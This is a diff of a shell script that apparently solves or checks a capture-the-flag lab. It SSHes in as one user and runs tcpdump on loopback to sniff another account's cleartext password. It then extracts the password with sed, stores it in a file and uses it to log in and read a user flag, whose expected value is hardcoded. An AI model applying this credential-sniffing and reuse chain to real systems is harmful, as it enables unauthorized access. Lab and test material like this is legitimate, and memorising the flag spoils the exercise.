@@ -155,6 +155,9 @@ printf '%s\n' "$maintenance_log" | grep -q "Authorization as sa_mark successful"
 capture_output="$(timeout 50 sshpass -p "$mark_password" ssh "${SSH_ARGS[@]}" mark@127.0.0.1 'timeout 40 tcpdump -ni lo -A -l -s0 "tcp dst port 5000" 2>/dev/null || true')"
 captured_password="$(printf '%s\n' "$capture_output" | sed -n 's/.*AUTH sa_mark \([A-Za-z0-9][A-Za-z0-9]*\).*/\1/p' | head -n1)"
 test -n "$captured_password"
+umask 077
+printf '%s\n' "$captured_password" > /tmp/cctv-captured-password
+chmod 0600 /tmp/cctv-captured-password
 
 user_flag="$(sshpass -p "$captured_password" ssh "${SSH_ARGS[@]}" sa_mark@127.0.0.1 'cat /home/sa_mark/user.txt')"
 test "$user_flag" = "TTP{cctv_sa_mark_user_39a7b5c1}"
